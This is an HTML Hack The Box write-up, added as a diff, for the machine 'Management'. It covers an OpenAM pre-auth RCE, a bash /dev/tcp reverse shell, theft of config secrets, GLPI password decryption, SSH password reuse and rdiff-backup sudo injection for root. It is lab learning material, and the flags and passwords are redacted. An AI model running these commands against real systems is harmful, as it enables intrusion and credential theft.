@@ -1,0 +1,382 @@
+<!DOCTYPE html>
+<html lang="en-GB">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Hack The Box: Management &mdash; Write-Up</title>
+  <style>
+    :root {
+      --htb-green: #9FEF00;
+      --htb-green-hover: #b4ff1a;
+      --htb-dark: #111927;
+      --htb-darker: #0B111A;
+      --htb-card: #141D2B;
+      --htb-border: #1E293B;
+      --htb-text: #94A3B8;
+      --htb-text-bright: #F8FAFC;
+      --htb-gray-muted: #64748B;
+      --code-bg: #070B11;
+    }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+      background-color: var(--htb-darker);
+      color: var(--htb-text);
+      line-height: 1.6;
+      margin: 0;
+      padding: 40px 20px;
+    }
+    .container {
+      max-width: 900px;
+      margin: 0 auto;
+    }
+    /* Navigation Badge Buttons */
+    .nav-bar {
+      margin-bottom: 24px;
+      display: flex;
+      gap: 10px;
+      flex-wrap: wrap;
+    }
+    .badge-btn {
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      background-color: rgba(159, 239, 0, 0.1);
+      color: var(--htb-green);
+      border: 1px solid rgba(159, 239, 0, 0.3);
+      padding: 8px 16px;
+      border-radius: 6px;
+      text-decoration: none;
+      font-weight: 600;
+      font-size: 0.9rem;
+      transition: all 0.2s ease-in-out;
+    }
+    .badge-btn:hover {
+      background-color: var(--htb-green);
+      color: var(--htb-darker);
+      border-color: var(--htb-green);
+      box-shadow: 0 0 12px rgba(159, 239, 0, 0.4);
+    }
+    h1, h2, h3 {
+      color: var(--htb-text-bright);
+      border-bottom: 1px solid var(--htb-border);
+      padding-bottom: 8px;
+    }
+    h1 {
+      font-size: 2.2rem;
+      border-bottom: 2px solid var(--htb-green);
+      margin-bottom: 24px;
+      letter-spacing: -0.5px;
+    }
+    h2 {
+      font-size: 1.4rem;
+      margin-top: 36px;
+      color: var(--htb-green);
+    }
+    h3 {
+      font-size: 1.15rem;
+      border-bottom: none;
+      margin-top: 24px;
+      color: var(--htb-text-bright);
+    }
+    .meta-box {
+      background: var(--htb-card);
+      border: 1px solid var(--htb-border);
+      border-radius: 8px;
+      padding: 18px;
+      margin-bottom: 24px;
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+      gap: 12px;
+    }
+    .meta-item strong {
+      display: block;
+      color: var(--htb-green);
+      font-size: 0.8em;
+      text-transform: uppercase;
+      letter-spacing: 0.8px;
+    }
+    .meta-item span {
+      color: var(--htb-text-bright);
+      font-size: 0.95rem;
+    }
+    .skills-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+      gap: 14px;
+      margin: 20px 0;
+    }
+    .skill-card {
+      background: var(--htb-card);
+      border: 1px solid var(--htb-border);
+      border-left: 3px solid var(--htb-green);
+      border-radius: 6px;
+      padding: 14px 16px;
+    }
+    .skill-card strong {
+      display: block;
+      color: var(--htb-text-bright);
+      margin-bottom: 4px;
+      font-size: 0.95rem;
+    }
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      margin: 16px 0;
+      background: var(--htb-card);
+      border-radius: 6px;
+      overflow: hidden;
+    }
+    th, td {
+      border: 1px solid var(--htb-border);
+      padding: 10px 14px;
+      text-align: left;
+    }
+    th {
+      background: #172033;
+      color: var(--htb-green);
+    }
+    code {
+      font-family: "SFMono-Regular", Consolas, "Liberation Mono", Menlo, Courier, monospace;
+      background: #1E293B;
+      color: var(--htb-green);
+      padding: 2px 6px;
+      border-radius: 4px;
+      font-size: 0.9em;
+    }
+    pre {
+      background: var(--code-bg);
+      border: 1px solid var(--htb-border);
+      border-radius: 6px;
+      padding: 16px;
+      overflow-x: auto;
+    }
+    pre code {
+      background: none;
+      color: #E2E8F0;
+      padding: 0;
+      font-size: 0.88em;
+    }
+    blockquote {
+      border-left: 4px solid var(--htb-green);
+      margin: 16px 0;
+      padding: 10px 16px;
+      background: var(--htb-card);
+      color: var(--htb-text-bright);
+      border-radius: 0 6px 6px 0;
+    }
+    ol, ul {
+      padding-left: 24px;
+    }
+    li {
+      margin-bottom: 8px;
+    }
+    .table-wrap {
+      overflow-x: auto;
+    }
+    p code, li code, td code, .skill-card code, .meta-item span {
+      overflow-wrap: anywhere;
+    }
+    @media (max-width: 600px) {
+      body { padding: 24px 14px; }
+      h1 { font-size: 1.7rem; }
+      th, td { padding: 8px; font-size: 0.85rem; }
+    }
+    .footer-nav {
+      margin-top: 40px;
+      padding-top: 20px;
+      border-top: 1px solid var(--htb-border);
+      display: flex;
+      gap: 12px;
+      flex-wrap: wrap;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="nav-bar">
+      <a class="badge-btn" href="https://github.com/b1scu1td3stroy3r" target="_blank">&#128025; GitHub Profile</a>
+      <a class="badge-btn" href="https://app.hackthebox.com/public/users/2571595" target="_blank">&#128681; Hack The Box Profile</a>
+      <a class="badge-btn" href="writeups.html">&#128221; Research &amp; Write-ups Hub</a>
+      <a class="badge-btn" href="arcade.html">&#127918; Arcade Hub</a>
+    </div>
+
+    <h1>Hack The Box: Management &mdash; Write-Up</h1>
+
+    <blockquote>
+      <strong>&#9888; Draft &mdash; do not publish.</strong> Management is an <strong>active</strong> machine.
+      Publishing a walkthrough of an active box breaches Hack The Box's content policy. Keep this private
+      until the machine retires, then delete this notice before publishing.
+    </blockquote>
+
+    <div class="meta-box">
+      <div class="meta-item">
+        <strong>Target OS</strong>
+        <span>Linux (Ubuntu 24.04.5 LTS)</span>
+      </div>
+      <div class="meta-item">
+        <strong>Target IP</strong>
+        <span>10.129.244.176</span>
+      </div>
+      <div class="meta-item">
+        <strong>Initial Access</strong>
+        <span>OpenAM Pre-Auth RCE (CVE-2026-33439) &rarr; GLPI Credential Decryption &rarr; SSH</span>
+      </div>
+      <div class="meta-item">
+        <strong>Privilege Escalation</strong>
+        <span>rdiff-backup sudo <code>--remote-schema</code> command injection</span>
+      </div>
+    </div>
+
+    <h2>Skills Used &amp; Key Concepts</h2>
+    <div class="skills-grid">
+      <div class="skill-card">
+        <strong>Network Enumeration</strong>
+        <span>Full TCP port discovery with Nmap, uncovering an SSO stack (OpenAM + OpenDJ) behind the usual SSH/HTTP services.</span>
+      </div>
+      <div class="skill-card">
+        <strong>Pre-Auth RCE (ForgeRock/OpenAM)</strong>
+        <span>Unauthenticated command execution through the <code>PWResetUserValidation</code> password-reset flow (CVE-2026-33439).</span>
+      </div>
+      <div class="skill-card">
+        <strong>Reverse Shell &amp; TTY Stabilisation</strong>
+        <span>Separating listener and trigger across two terminals, then upgrading to a full PTY with <code>python3 pty.spawn</code> and <code>stty raw -echo</code>.</span>
+      </div>
+      <div class="skill-card">
+        <strong>GLPI Credential Decryption</strong>
+        <span>Recovering a reversibly-stored LDAP bind password from <code>glpi_authldaps</code> using GLPI's own XChaCha20-Poly1305 key file.</span>
+      </div>
+      <div class="skill-card">
+        <strong>Password Reuse / Lateral Movement</strong>
+        <span>Reusing a recovered service-account password to authenticate as a human user over SSH.</span>
+      </div>
+      <div class="skill-card">
+        <strong>Sudo Misconfiguration Abuse</strong>
+        <span>Exploiting a caller-controlled <code>--remote-schema</code> in <code>rdiff-backup</code> run via sudo to read root-owned files.</span>
+      </div>
+    </div>
+
+    <h2>1. Reconnaissance &amp; Port Scanning</h2>
+    <p>A full TCP port sweep was run against the target. An initial scan returned only 22, 80 and 443; a re-scan moments later (the directory services were still coming up after boot) revealed the full SSO stack:</p>
+    <pre><code>nmap -p- --min-rate=1000 -T4 -Pn 10.129.244.176
+nmap -p 22,80,443,1689,4444,36713,50389 -sVC -Pn 10.129.244.176</code></pre>
+    <pre><code>PORT      STATE  SERVICE  VERSION
+22/tcp    open   ssh      OpenSSH 9.6p1 Ubuntu
+80/tcp    open   http     nginx 1.24.0 (Ubuntu)
+443/tcp   open   ssl/http nginx 1.24.0 (Ubuntu)
+1689/tcp  open   java-rmi Java RMI (OpenDJ JMX stub)
+4444/tcp  open   ssl/ldap OpenDJ Administration Connector
+50389/tcp open   ldap     (Anonymous bind OK)</code></pre>
+    <p>Service breakdown:</p>
+    <ul>
+      <li><strong>Port 22 (SSH):</strong> OpenSSH on Ubuntu.</li>
+      <li><strong>Port 443 (HTTPS):</strong> nginx; the certificate names <code>management.htb</code> and <code>sso.management.htb</code> (SAN <code>*.management.htb</code>), and the root redirects to <code>https://management.htb/</code>.</li>
+      <li><strong>Ports 1689 / 4444 / 50389:</strong> a ForgeRock-style directory stack &mdash; the RMI registry exposes an <code>org.opends</code> JMX stub, 4444 is the OpenDJ Administration Connector, and 50389 is LDAP with anonymous bind permitted.</li>
+    </ul>
+    <p>The discovered hostnames were added to <code>/etc/hosts</code>:</p>
+    <pre><code>echo "10.129.244.176 management.htb sso.management.htb" | sudo tee -a /etc/hosts</code></pre>
+
+    <h2>2. LDAP Enumeration (Anonymous Bind)</h2>
+    <p>Querying the root DSE over the anonymous bind confirmed the product and base naming context:</p>
+    <pre><code>ldapsearch -x -H ldap://10.129.244.176:50389 -b "" -s base "(objectClass=*)" "*" +</code></pre>
+    <blockquote>
+      <code>vendorVersion: OpenDJ Server 5.0.3</code> &mdash; <code>namingContexts: dc=management,dc=htb</code>
+    </blockquote>
+    <p>A subtree search beneath that base, however, returned <strong>zero entries</strong> &mdash; the directory is protected by ACIs rather than being empty, so anonymous access yields no users or secrets:</p>
+    <pre><code>ldapsearch -x -H ldap://10.129.244.176:50389 -b "dc=management,dc=htb" "(objectClass=*)"
+# result: 0 Success, numEntries 0</code></pre>
+    <p>This was a dead end for direct credential harvesting, so the focus shifted to the OpenAM web front end.</p>
+
+    <h2>3. Foothold &mdash; OpenAM Pre-Auth RCE (CVE-2026-33439)</h2>
+    <p>The OpenDJ backend fronts an OpenAM instance at <code>sso.management.htb</code>. The password-reset endpoint <code>PWResetUserValidation</code> is vulnerable to unauthenticated remote command execution. A public proof-of-concept was used to confirm execution:</p>
+    <pre><code>git clone https://github.com/infernosalex/CVE-2026-33439-Python-PoC
+cd CVE-2026-33439-Python-PoC
+
+python3 exploit.py --url https://sso.management.htb/openam/ui/PWResetUserValidation 'id'
+# [+] HTTP 200
+# uid=996(openam) gid=987(openam) groups=987(openam)</code></pre>
+    <p>With pre-auth execution confirmed as the <code>openam</code> service account, a reverse shell was staged. The listener and the trigger must run in <strong>separate terminals</strong> &mdash; a foreground listener blocks the prompt, so the exploit that fires the callback cannot run in the same window.</p>
+    <pre><code># Terminal A &mdash; listener
+nc -lvnp 4444</code></pre>
+    <pre><code># Terminal B &mdash; trigger (from inside the cloned repo directory)
+python3 exploit.py --url https://sso.management.htb/openam/ui/PWResetUserValidation \
+  'bash -c "bash -i >&amp; /dev/tcp/10.10.15.51/4444 0>&amp;1"'</code></pre>
+    <p>The PoC request times out on Terminal B &mdash; that is cosmetic; it holds the request open while the callback lands. The caught shell was then upgraded to a full PTY:</p>
+    <pre><code>python3 -c 'import pty; pty.spawn("/bin/bash")'
+export TERM=xterm
+# Ctrl-Z
+stty raw -echo; fg</code></pre>
+    <blockquote>
+      Connection received &mdash; interactive shell as <code>openam@management</code>.
+    </blockquote>
+
+    <h2>4. Configuration File Looting</h2>
+    <p>As the <code>openam</code> user, the OpenAM and GLPI configuration directories yielded stored secrets:</p>
+    <pre><code>openam@management:/$ cat /opt/openam/config/openam/.storepass
+[REDACTED_CREDENTIALS]
+
+openam@management:/$ cat /opt/openam/config/openam/.keypass
+changeit                      # OpenAM default, left unchanged
+
+openam@management:/$ cat /opt/glpi/config/config_db.php</code></pre>
+    <pre><code>class DB extends DBmysql {
+    public $dbhost     = '127.0.0.1';
+    public $dbuser     = 'glpi';
+    public $dbpassword = '[REDACTED_CREDENTIALS]';
+    public $dbdefault  = 'glpidb';
+}</code></pre>
+    <p>The presence of a GLPI install with working local MySQL credentials opened the path forward.</p>
+
+    <h2>5. GLPI Database &amp; Credential Decryption</h2>
+    <p>Logging into the GLPI database and dumping the configured LDAP directory revealed the bind account and its stored password:</p>
+    <pre><code>mysql -u glpi -p'[REDACTED_CREDENTIALS]' -h 127.0.0.1 glpidb -e "SELECT * FROM glpi_authldaps\G"</code></pre>
+    <pre><code>rootdn:        cn=svc-glpi,ou=services,dc=management,dc=htb
+rootdn_passwd: avrqW65aZWKzLAKWhPxZGn1eLj3yYAnwUp08mEazsJUWfI5cqbaP6vM12w0p/ykpmyO3Pw==</code></pre>
+    <p>GLPI must replay this password to the directory, so it is stored <strong>reversibly</strong>, not hashed. The ciphertext is XChaCha20-Poly1305-IETF, encrypted with GLPI's own key file sitting beside the config (<code>glpicrypt.key</code>). Decrypting it with GLPI's own scheme &mdash; nonce taken from the leading bytes and reused as additional data, exactly as GLPI does &mdash; recovers the plaintext:</p>
+    <pre><code>php -r "
+\$key        = file_get_contents('/opt/glpi/config/glpicrypt.key');
+\$ciphertext = base64_decode('avrqW65aZWKzLAKWhPxZGn1eLj3yYAnwUp08mEazsJUWfI5cqbaP6vM12w0p/ykpmyO3Pw==');
+\$nonce      = substr(\$ciphertext, 0, SODIUM_CRYPTO_AEAD_XCHACHA20POLY1305_IETF_NPUBBYTES);
+\$data       = substr(\$ciphertext, SODIUM_CRYPTO_AEAD_XCHACHA20POLY1305_IETF_NPUBBYTES);
+echo sodium_crypto_aead_xchacha20poly1305_ietf_decrypt(\$data, \$nonce, \$nonce, \$key) . PHP_EOL;
+"
+# [REDACTED_CREDENTIALS]</code></pre>
+
+    <h2>6. Lateral Movement &amp; User Flag</h2>
+    <p>The recovered <code>svc-glpi</code> password had been reused for the human account <code>owen</code>, granting SSH access:</p>
+    <pre><code>ssh owen@management.htb
+owen@management.htb's password: [REDACTED_CREDENTIALS]</code></pre>
+    <pre><code>owen@management:~$ ls
+user.txt
+
+owen@management:~$ cat user.txt
+[REDACTED_USER_FLAG]</code></pre>
+
+    <h2>7. Privilege Escalation via rdiff-backup Sudo</h2>
+    <p>Enumerating sudo rights for <code>owen</code> showed permission to run the <code>rdiff-backup</code> server component as root. <code>rdiff-backup</code> drives its <em>remote</em> side through a <code>--remote-schema</code> command that the caller fully controls &mdash; so injecting <code>sudo</code> into that schema causes the server half to execute as root and read root-only files:</p>
+    <pre><code>rdiff-backup \
+  --remote-schema "sudo /usr/bin/rdiff-backup --server --restrict-path /opt/backup --restrict-mode read-only --restrict-path %s" \
+  backup /::/root /tmp/root_backup</code></pre>
+    <p>This mirrors root's home directory into a location owned by <code>owen</code>. The trailing <code>--restrict-path</code> arguments are cosmetic padding to mimic the legitimate schema. The root flag (and root's <code>.ssh</code> private key, for a cleaner shell) is then readable:</p>
+    <pre><code>owen@management:~$ ls -la /tmp/root_backup
+-rw-r----- 1 owen owen   33 Dec 22 12:02 root.txt
+drwx------ 2 owen owen 4096 Sep  7 11:41 .ssh
+
+owen@management:~$ cat /tmp/root_backup/root.txt
+[REDACTED_ROOT_FLAG]</code></pre>
+
+    <h2>Key Takeaways</h2>
+    <ul>
+      <li><strong>GLPI stores LDAP bind passwords reversibly.</strong> The <code>glpi_authldaps.rootdn_passwd</code> blob is decryptable with the <code>glpicrypt.key</code> stored right beside it &mdash; always grab the key, not just the DB.</li>
+      <li><strong>Service-account passwords get reused for humans.</strong> Always spray a recovered credential against SSH and other accounts.</li>
+      <li><strong>Backup tools with a caller-controlled remote schema plus sudo are a root primitive.</strong> <code>rdiff-backup</code>, <code>rsync</code> and <code>borg</code> all deserve this scrutiny.</li>
+    </ul>
+
+    <!-- Footer Navigation -->
+    <div class="footer-nav">
+      <a class="badge-btn" href="writeups.html">&#128221; Back to Write-ups Hub</a>
+      <a class="badge-btn" href="arcade.html">&#127918; Arcade Hub</a>
+      <a class="badge-btn" href="https://github.com/b1scu1td3stroy3r" target="_blank">&#128025; GitHub Profile</a>
+    </div>
+  </div>
+</body>
+</html>
